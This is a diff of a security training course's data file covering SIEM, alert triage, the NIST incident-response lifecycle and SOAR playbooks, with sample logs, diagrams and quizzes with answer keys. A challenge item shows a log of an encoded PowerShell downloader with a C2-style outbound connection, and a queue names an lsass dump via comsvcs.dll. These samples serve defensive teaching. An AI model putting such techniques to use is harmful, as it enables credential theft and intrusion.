-<p><strong>Threat hunting</strong> = proactive search without an alert: hypothesis-driven ('if I were in this network, I'd…'), data-driven (anomaly clustering), or intel-driven (a new TTP report). Hunt findings become detection rules — the loop that makes a SOC improve.</p>
-<div class="warstory">FireEye's 2020 discovery of SolarWinds started as an anomaly hunt — a suspicious MFA registration for a test account. No alert existed for that pattern; a curious analyst's follow-up unraveled the largest supply-chain espionage operation to date.</div>`,
-        recall: "T1 triage, T2 investigate, T3 hunt/engineer. MTTD/MTTR = the metrics. Triage: validate → enrich → decide → document. Pyramid of pain: hunt TTPs, not hashes. Hunting feeds detections.",
-        quiz: [
-          { q: "Blocking a file hash sits at what point of the Pyramid of Pain?", o: ["The top — most painful to attacker", "The bottom — trivially evaded by recompiling", "The middle", "Not on the pyramid"], a: 1, why: "Hashes change with any byte of modification — the cheapest indicator for an attacker to rotate. TTPs sit at the painful top." },
-          { q: "Tier 1 SOC analysts primarily…", o: ["Write exploit code", "Triage alerts: validate, enrich, escalate or close", "Design zero-trust architecture", "Negotiate ransoms"], a: 1, why: "T1 is the alert floor — deciding what's real and documenting it. T2/T3 handle deeper investigation and hunting." },
-          { q: "MTTD improvement is best achieved by…", o: ["More firewall rules", "Better detection coverage and correlation on high-signal telemetry", "Longer log retention alone", "Faster patching only"], a: 1, why: "You can't respond to what you don't see; detection engineering (coverage of TTPs, quality correlation) drives time-to-detect." },
-        ],
+      diagram: { title: "From raw logs to detection", svg: `<svg viewBox="0 0 720 220" xmlns="http://www.w3.org/2000/svg"><rect x="20" y="20" width="170" height="36" fill="none" stroke="hsl(217 32% 30%)"/><text x="105" y="43" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">endpoints (4624/4688)</text><rect x="20" y="90" width="170" height="36" fill="none" stroke="hsl(217 32% 30%)"/><text x="105" y="113" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">network (fw, Zeek)</text><rect x="20" y="160" width="170" height="36" fill="none" stroke="hsl(217 32% 30%)"/><text x="105" y="183" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">cloud (audit logs)</text><line x1="190" y1="38" x2="250" y2="95" stroke="hsl(217 32% 30%)"/><polygon points="250,95 241,88 240,98" fill="hsl(217 32% 30%)"/><line x1="190" y1="108" x2="250" y2="108" stroke="hsl(217 32% 30%)"/><polygon points="250,108 240,103 240,113" fill="hsl(217 32% 30%)"/><line x1="190" y1="178" x2="250" y2="120" stroke="hsl(217 32% 30%)"/><polygon points="250,120 240,122 245,112" fill="hsl(217 32% 30%)"/><rect x="250" y="75" width="140" height="66" fill="none" stroke="hsl(217 32% 30%)"/><text x="320" y="103" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">collector</text><text x="320" y="121" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">parse / normalize</text><line x1="390" y1="108" x2="440" y2="108" stroke="hsl(217 32% 30%)"/><polygon points="440,108 430,103 430,113" fill="hsl(217 32% 30%)"/><rect x="440" y="75" width="160" height="66" fill="none" stroke="hsl(142 76% 36%)"/><text x="520" y="103" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">SIEM</text><text x="520" y="121" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">correlate / alert</text><line x1="600" y1="108" x2="640" y2="108" stroke="hsl(217 32% 30%)"/><polygon points="640,108 630,103 630,113" fill="hsl(217 32% 30%)"/><rect x="640" y="75" width="60" height="66" fill="none" stroke="hsl(217 32% 30%)"/><text x="670" y="113" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">SOC</text></svg>` },
+      recall: `SIEM = centralize, normalize, correlate, retain. Coverage and synchronized clocks are prerequisites; encoded commands and off-hours logons are the classic first pivots.`,
+      quiz: [
+        { q: "In the artifact's correlated view, why is the 4688 line with -enc significant?", o: ["-enc disables PowerShell script block logging for that process", "Base64-encoded command lines are a common obfuscation for downloader one-liners and deserve decoding", "Event 4688 only fires for encoded processes", "It proves the 4624 logon in the next line is malicious"], a: 1, why: "Encoding hides intent from casual review — decode to see the command. It neither disables logging nor proves the adjacent logon." },
+        { q: "Firewall logs arrive 20 minutes behind endpoint logs. What breaks first?", o: ["Storage deduplication fails on the collector", "Correlation rules with tight time windows — like the artifact's 7-second pairing — stop matching, and timeline accuracy degrades", "The SIEM cannot ingest out-of-order events at all", "Retention drops from 90 days to 1 day"], a: 1, why: "Correlation assumes comparable timestamps; unsynchronized or delayed sources silently break time-window rules. NTP discipline is a detection control." },
+        { q: "Coverage review: which gap most reduces ransomware detection value?", o: ["No DHCP audit logs retained beyond 30 days", "No file-server object-access audit (4663) and no EDR process telemetry from servers", "Mail flow logs older than 30 days archived to cold storage", "A weather API feed on the operations dashboard"], a: 1, why: "Ransomware announces itself as mass file modification and unusual process behavior on servers; without those events, detection starts at encryption." },
+      ],
+    },
+
+    {
+      id: "triage", title: "Detection, triage & the SOC model", mins: 6,
+      intro: `<p>Triage decides, with evidence, what deserves analyst hours now. Priority comes from impact and confidence — not from how loud the alert is. Alert quality is tuned over time; dismissing without documenting just re-runs the same queue tomorrow.</p>`,
+      artifact: {
+        caption: "SOC queue snapshot, 09:00",
+        type: "table",
+        body: `id     sev  alert                                          status\n4812   P1   EDR: lsass dump via comsvcs.dll on DC-01        new\n4813   P3   PUA: win32/installcore (adware) on WS-2210      new\n<span class="hl">4814   P2   impossible travel: vpn r.diaz (Dublin 8 min after Brasilia)</span>  new\n4815   P4   http 404 spike from scanner 10.9.4.20           closed-FP`,
+        notes: `<p><span class="an">Read</span>4812 first: credential dumping on a domain controller is high impact and high confidence. 4814 is plausible but checkable in a minute — VPN egress geography routinely makes legitimate travel look impossible. 4815 is already documented as a false positive; re-closing it without tuning the rule is how queues rot.</p>`,
       },
-      {
-        id: "ir", title: "Incident Response Lifecycle (NIST 800-61)", mins: 8, tag: "Core framework",
-        content: `
-<p>The canonical cycle — memorize the order, interviewers ask:</p>
-<ul>
-<li><strong>1. Preparation</strong> — playbooks, contacts, tooling, retainers, practice (tabletop exercises). Where 90% of IR success is decided.</li>
-<li><strong>2. Detection & Analysis</strong> — is it an incident? Scope it: what, when, who, how wide. Establish timeline, classify severity.</li>
-<li><strong>3. Containment</strong> — stop the bleeding: isolate hosts, disable accounts, block C2. Short-term vs system-wide; preserve evidence <em>while</em> containing.</li>
-<li><strong>4. Eradication</strong> — remove the cause: patch, delete persistence, rotate credentials (ALL of them —assume the intruder saw everything).</li>
-<li><strong>5. Recovery</strong> — restore from known-good, monitor intensively, staged return to production.</li>
-<li><strong>6. Post-Incident / Lessons Learned</strong> — blameless review within 2 weeks; every finding becomes a control, a detection, or a playbook change.</li>
-</ul>
-<div class="keypoint">Containment ordering under time pressure: isolate first, investigate second. A disk image can wait an hour; an active attacker enumerating your domain cannot. And rotate credentials last-to-first: credentials stolen earliest are rotated last in most panics — invert that.</div>
-<p>Related frameworks: <strong>SANS 6-step</strong> (adds Identification separately), <strong>MITRE ATT&CK</strong> for mapping behavior (see Level 3). Evidence handling basics: capture volatile data (memory!) before powering off, hash images, maintain chain of custody — full depth in the forensics module.</p>
-<div class="warstory">The organizations that emerged strongest from 2021's ransomware wave shared one trait: they'd run tabletop exercises. The first time you practice 'the domain controller is down, who has the break-glass creds?' must never be during the real outage.</div>`,
-        recall: "Preparation → Detection/Analysis → Containment → Eradication → Recovery → Lessons Learned. Isolate before investigating. Rotate ALL credentials at eradication. Blameless post-mortem ≤2 weeks. Tabletop = preparation.",
-        quiz: [
-          { q: "Correct NIST IR lifecycle order?", o: ["Detect, Prepare, Contain, Recover, Eradicate, Lessons", "Preparation, Detection & Analysis, Containment, Eradication, Recovery, Post-Incident", "Contain, Detect, Prepare, Lessons, Recover, Eradicate", "Prepare, Contain, Detect, Recover, Eradicate, Lessons"], a: 1, why: "NIST 800-61: Preparation → D&A → Containment → Eradication → Recovery → Lessons Learned — the exam and interview standard." },
-          { q: "During active ransomware encryption, the correct first move is…", o: ["Power off everything", "Isolate affected systems from the network while preserving volatile evidence", "Pay the ransom", "Reimage immediately"], a: 1, why: "Network isolation stops spread and preserves memory/process state for forensics; immediate power-off destroys volatile evidence." },
-          { q: "Why rotate all credentials at eradication, not just compromised ones?", o: ["Compliance paperwork", "You must assume the intruder observed more credentials than you know about", "It's faster", "Only admins need it"], a: 1, why: "Attackers harvest broadly (memory, tickets, shares). The credential you didn't know they saw is the one that re-enters you." },
-        ],
+      recall: `Triage = impact x confidence, evidence first. Credential theft on infrastructure outranks noise; verify identity alerts against ground truth (VPN geo, asset data) before escalating.`,
+      quiz: [
+        { q: "In the artifact's queue, which alert do you work first and why?", o: ["4814 — identity alerts always outrank endpoint alerts", "4812 — lsass access on a domain controller implies likely credential theft with domain-wide blast radius", "4813 — adware is a common initial entry for ransomware", "4815 — threshold alerts indicate active scanning of the estate"], a: 1, why: "Impact x confidence puts DC credential dumping on top; adware and 404 noise wait, and the VPN alert gets a one-minute geo check." },
+        { q: "For 4814, the user logs in from Dublin 8 minutes after a Brasília session. Best first check?", o: ["Disable the account pending full forensic capture", "VPN gateway egress/geo data and recent user activity — concentrator locations routinely fake impossible travel", "Reboot the VPN concentrator to clear stale sessions", "Permanently allowlist both IP addresses in conditional access"], a: 1, why: "Impossible-travel rules are noisy around VPN egress; compare against gateway telemetry before acting on the identity." },
+        { q: "The same adware alert (4813) fires 30 times a week. Professional response?", o: ["Raise its severity to P2 until it is investigated properly", "Tune: auto-close known-harmless variants, alert only on execution or persistence, and document the decision", "Create a suppress-all rule for PUA detections estate-wide", "Escalate every instance to tier 2 for manual review"], a: 1, why: "Tuning reduces noise while keeping signal — alert on the behavior that matters. Blanket suppression and manual escalation both scale badly." },
+      ],
+    },
+
+    {
+      id: "ir", title: "Incident response lifecycle (NIST 800-61)", mins: 7,
+      intro: `<p>NIST 800-61 defines four phases: preparation; detection &amp; analysis; containment, eradication &amp; recovery; post-incident activity. The loop closes — every lesson feeds preparation. Under pressure, the hard parts are sequencing and evidence handling, not the diagram.</p>`,
+      artifact: {
+        caption: "INC-2026-1121 mapped to NIST phases",
+        type: "table",
+        body: `Preparation            playbooks + contacts tested 11/02; EDR baselines current\n<span class="hl">Detection &amp; Analysis    11/21 02:14 SIEM correlation alert; 03:00 scope = 3 hosts, 1 DA credential</span>\nContainment            04:10 hosts isolated at switch; DA account disabled; sessions revoked\nEradication &amp; Recovery 11/22 2 hosts reimaged from golden image; restore from 11/20 backup; verified clean\nPost-Incident          RCA 11/29 -&gt; actions: patch VPN CVE, phishing-resistant MFA, backup isolation`,
+        notes: `<p><span class="an">Read</span>Containment before eradication: isolate, disable, revoke — <strong>then</strong> reimage and restore, or the attacker's standing access undoes the cleanup. Every post-incident action names a phase-1 gap the next preparation cycle should close.</p>`,
       },
-      {
-        id: "soar", title: "Playbooks, SOAR & Metrics", mins: 6,
-        content: `
-<p><strong>SOAR</strong> (Security Orchestration, Automation and Response) executes playbooks across tools automatically: alert → enrich (VirusTotal, whois, CMDB lookup) → auto-contain (isolate host, disable account) → ticket → notify. The goal: humans handle judgment; machines handle repetition.</p>
-<p>Automate the top alert types first — phishing email triage, impossible-travel verification, known-bad hash host isolation. Automating poorly-understood alerts just produces faster wrong decisions; document the playbook <em>before</em> automating it. Always design a <strong>kill switch</strong> — an automated isolation rule that disables an CFO's account during a board demo is a career lesson in circuit breakers.</p>
-<p>SOC metrics beyond MTTD/MTTR: alert volume vs analyst capacity (burnout predictor), false-positive rate per rule, coverage mapped to MITRE ATT&CK (which techniques have NO detection?), and dwell time. Present these to leadership in risk terms, not tool terms.</p>
-<div class="keypoint">The ATT&CK coverage heat map is the most honest SOC metric: rows = techniques, columns = detections. Empty rows aren't failures — they're next quarter's roadmap, and they turn 'we need budget' into a picture leadership understands.</div>
-<div class="warstory">Teams that automated containment before playbooks repeatedly isolated database servers mid-transaction because a rule matched 'anomalous query volume' — a nightly ETL job. Order matters: playbook → validate against reality → automate → monitor the automation.</div>`,
-        recall: "SOAR = playbooks executed across tools. Automate repetition, not judgment. Kill switch on every automation. Metrics: MTTD/MTTR, FP rate, ATT&CK coverage map, burnout indicators.",
-        quiz: [
-          { q: "The best first candidates for SOAR automation are alerts that are…", o: ["Rare and complex", "High-volume, well-understood, with clear response actions", "Politically sensitive", "Newly discovered"], a: 1, why: "Automation pays off on repetition and clarity — phishing triage and hash isolation — while judgment-heavy rare cases stay human." },
-          { q: "An ATT&CK coverage heat map primarily shows…", o: ["Analyst shift schedules", "Which attacker techniques your detections cover — and the gaps", "License utilization", "Network topology"], a: 1, why: "Mapping detections to ATT&CK techniques exposes uncovered TTPs — the roadmap for detection engineering." },
-          { q: "Why must every automated containment action have a kill switch?", o: ["Compliance requires it", "Automation will eventually act wrongly on legitimate business activity — you need instant human override", "It reduces CPU", "Vendors demand it"], a: 1, why: "False positives at machine speed can halt business processes in seconds; the override path is part of the design, not an afterthought." },
-        ],
+      diagram: { title: "NIST 800-61 lifecycle", svg: `<svg viewBox="0 0 720 200" xmlns="http://www.w3.org/2000/svg"><rect x="20" y="60" width="150" height="60" fill="none" stroke="hsl(217 32% 30%)"/><text x="95" y="86" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">Preparation</text><text x="95" y="104" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">playbooks, baselines</text><line x1="170" y1="90" x2="210" y2="90" stroke="hsl(217 32% 30%)"/><polygon points="210,90 200,85 200,95" fill="hsl(217 32% 30%)"/><rect x="210" y="60" width="150" height="60" fill="none" stroke="hsl(217 32% 30%)"/><text x="285" y="86" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">Detection &amp;</text><text x="285" y="104" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">Analysis</text><line x1="360" y1="90" x2="400" y2="90" stroke="hsl(217 32% 30%)"/><polygon points="400,90 390,85 390,95" fill="hsl(217 32% 30%)"/><rect x="400" y="60" width="170" height="60" fill="none" stroke="hsl(217 32% 30%)"/><text x="485" y="86" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">Containment,</text><text x="485" y="104" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">Eradication, Recovery</text><line x1="570" y1="90" x2="600" y2="90" stroke="hsl(217 32% 30%)"/><polygon points="600,90 590,85 590,95" fill="hsl(217 32% 30%)"/><rect x="600" y="60" width="100" height="60" fill="none" stroke="hsl(142 76% 36%)"/><text x="650" y="86" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">Post-Incident</text><text x="650" y="104" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">lessons learned</text><line x1="650" y1="120" x2="650" y2="165" stroke="hsl(217 32% 30%)"/><line x1="650" y1="165" x2="95" y2="165" stroke="hsl(217 32% 30%)"/><line x1="95" y1="165" x2="95" y2="130" stroke="hsl(217 32% 30%)"/><polygon points="95,130 90,140 100,140" fill="hsl(217 32% 30%)"/><text x="372" y="160" text-anchor="middle" fill="hsl(215 20% 65%)" font-family="monospace" font-size="11">lessons feed preparation</text></svg>` },
+      recall: `Prepare, detect &amp; analyze, contain/eradicate/recover, learn. Contain before you clean; preserve volatile evidence before you power off; feed lessons back into preparation.`,
+      quiz: [
+        { q: "In the artifact timeline, why disable the DA account and revoke sessions before reimaging any host?", o: ["Disabled accounts make reimaging faster", "Active credentials and sessions are the attacker's foothold — cleanup without revoking them invites re-entry", "EDR cannot run while a DA session is open", "The backup restore job requires the account to be disabled"], a: 1, why: "Eradication removes the malware; containment removes the access. Skipping the second makes the first temporary." },
+        { q: "Responders power off three suspected hosts to 'freeze the evidence'. What is lost?", o: ["Nothing — a disk image captures all relevant evidence", "Volatile evidence: process lists, network connections, loaded modules, memory contents", "Only the MFT and USN journal entries", "The 4624/4625 authentication event history"], a: 1, why: "Memory and live state vanish at power-off; capture RAM and network state first, then image disk — order of volatility." },
+        { q: "For post-incident actions to have any effect, where must they land?", o: ["In the RCA appendix, ready for the next annual audit", "In preparation: playbooks, detections, patching and training — before the next incident", "In next cycle's capital budget request", "In the ticketing system as P4 backlog items"], a: 1, why: "The lifecycle only improves through the preparation phase; unread RCAs and P4 backlog are where lessons go to die." },
+      ],
+    },
+
+    {
+      id: "soar", title: "Playbooks, SOAR & metrics", mins: 6,
+      intro: `<p>SOAR executes playbook steps mechanically — enrichment, containment, ticketing — so analysts spend judgment on judgment calls. Metrics keep the program honest: MTTA/MTTR for speed, precision for alert quality. Automating the wrong step just scales the wrong behavior.</p>`,
+      artifact: {
+        caption: "playbook: phish-report-triage.yaml",
+        type: "policy",
+        body: `trigger: user_forwarded_phish\nsteps:\n  - extract_iocs: urls, attachment_hashes, sender\n  - enrich: virustotal, internal_proxy_logs, mail_auth_headers\n  - <span class="hl">if recipients &gt; 5: purge_message from all mailboxes</span>\n  - if creds_submitted: force_password_reset + revoke_sessions\n  - else: notify_soc + close_ticket\nmetrics:\n  mtta_target: 5m        # time to first analyst action\n  mttr_target: 30m       # containment complete\n  precision_target: 0.8  # true positives / total alerts`,
+        notes: `<p><span class="an">Read</span>The auto-purge is gated on <strong>more than five recipients</strong> — blast radius justifies automation. Credential submission triggers identity response, not just mail cleanup, because the damage starts after the click. The precision target keeps tuning pressure on detections.</p>`,
       },
+      recall: `Automate enrichment and scoped containment; gate mass actions on blast radius; keep human approval where business impact is broad. Measure speed (MTTA/MTTR) and quality (precision) together.`,
+      quiz: [
+        { q: "In the artifact playbook, why is auto-purge gated on recipients &gt; 5 rather than run on every report?", o: ["Mailbox API rate limits make small purges impossible", "Automation risk scales with blast radius — mass action needs stronger evidence, single-mailbox cases get analyst review", "Purges require executive approval above five mailboxes", "VirusTotal enrichment only completes for large campaigns"], a: 1, why: "Mass actions are where a wrong IOC does damage; the gate ties automation authority to evidence strength and scope." },
+        { q: "After SOAR rollout, MTTR (containment complete) drops from 4h to 40m, but incident recurrence doubles. Best interpretation?", o: ["The metric improved — declare the program successful", "Fast containment without root-cause closure drives recurrence — pair MTTR with detection coverage and root-cause-closure metrics", "MTTR should be measured from alert creation instead of detection", "Recurrence is statistically unrelated to response metrics"], a: 1, why: "Speed that skips eradication and root cause just resets the clock; a good program measures closure, not only velocity." },
+        { q: "Which step must keep a human approval gate even in a mature SOAR deployment?", o: ["Extracting IOCs from the reported email", "Enrichment lookups against VirusTotal and proxy logs", "Mass actions like disabling accounts or isolating hosts with broad business impact", "Creating and assigning the incident ticket"], a: 2, why: "Reversible lookups automate freely; actions that stop production or lock out staff deserve an approval step scoped by criticality." },
+      ],
+    },
+
     ],
+
     challenge: [
-      { q: "Correct containment principle during an active intrusion?", o: ["Investigate fully before touching anything", "Isolate affected systems first, preserve evidence while containing", "Reimage immediately", "Wait for malware signatures"], a: 1, why: "Active attackers scale damage by the minute; isolation halts spread, and volatile data can still be captured from the isolated host." },
-      { q: "A SIEM correlation rule flags a NY login followed by a Singapore login 20 minutes later. This is…", o: ["Signature-based detection", "Impossible-travel correlation", "A honeypot", "UEBA retention"], a: 1, why: "Cross-source correlation on time+geography — the classic impossible-travel detection pattern." },
-      { q: "Which IR phase produces the control and detection changes that prevent recurrence?", o: ["Containment", "Post-incident lessons learned", "Recovery", "Preparation"], a: 1, why: "The blameless review converts findings into roadmap items — the phase that compounds your security maturity." },
-      { q: "The Pyramid of Pain says the hardest indicator class for attackers to change is…", o: ["File hashes", "IP addresses", "Domain names", "TTPs (behaviors)"], a: 3, why: "Behavioral tradecraft is embedded in how the group operates — changing it costs real time and skill. Detections should target it." },
-      { q: "First step when a SOAR playbook isolates a production database by mistake?", o: ["Delete the playbook", "Trigger the kill switch/override, restore the host, then tune the rule", "Disable the SIEM", "Blame the analyst"], a: 1, why: "Kill switch exists for exactly this; then the false-positive condition gets tuned — automation is code and needs incident handling too." },
+      { q: "A new SIEM deployment: which onboarding order maximizes early detection value?", o: ["DHCP, then printer logs, then badge-reader data", "Identity events (logons, MFA changes), endpoint process telemetry, then perimeter/proxy — highest-signal sources first", "All sources equally, ordered alphabetically by vendor", "Firewall logs only, until the team is trained"], a: 1, why: "Detections chain from identity to endpoint to network; boarding in signal order produces working correlations in weeks, not quarters." },
+      { q: "The queue shows a 7-second pairing of an encoded PowerShell process and an outbound flow to a suspicious IP on the same host. What action does this fidelity justify?", ctx: `03:11:02 4688 powershell.exe -enc SQBFAFgA...\n03:11:09 fw allow dst=185.220.101.44:443`, o: ["Close as duplicate — EDR will handle it automatically", "Escalate to incident: correlated process-plus-C2 within one window justifies containment, not just a ticket", "Raise the correlation threshold to reduce noise", "Email the user to confirm whether the activity was theirs"], a: 1, why: "Multi-source correlation on one host in one window is high-confidence detection; treat it as an incident trigger, not a queue item." },
+      { q: "MTTA is 12 minutes and alert volume doubled after new detections shipped. What changes first?", o: ["Hire two more analysts immediately", "Measure precision per rule and tune or auto-close the noisiest before adding staff", "Raise every alert threshold by 50 percent", "Move the SOC to 24/7 shift coverage"], a: 1, why: "Volume without precision burns analysts; tune the rules that generate the noise first, then size the team against the honest remainder." },
+      { q: "During an active intrusion, the IR lead wants to wait for 'full certainty' before containing. The counter-argument?", o: ["Waiting is correct — premature containment destroys evidence", "Containment (isolate, revoke) proceeds in parallel with analysis; delay lets attacker persistence deepen while isolation preserves evidence anyway", "Containment requires legal approval in every jurisdiction first", "EDR quarantine makes disk forensics impossible"], a: 1, why: "Isolation freezes the attacker without destroying artifacts; the certainty-first stance usually means acting after the exfiltration." },
+      { q: "Your playbook auto-isolated a build server mid-deploy on a 'C2 beacon' detection. Best design change?", o: ["Remove auto-isolation from the playbook entirely", "Scope automation by asset criticality: auto-isolate workstations, require approval for server and production roles", "Raise the beacon-detection threshold to one hour", "Exclude all servers from EDR telemetry to avoid false triggers"], a: 1, why: "Automation authority should match blast radius; criticality-scoped approval keeps the speed where it is safe and judgment where it is not." },
     ],
   },
-]});
+
+  ]});
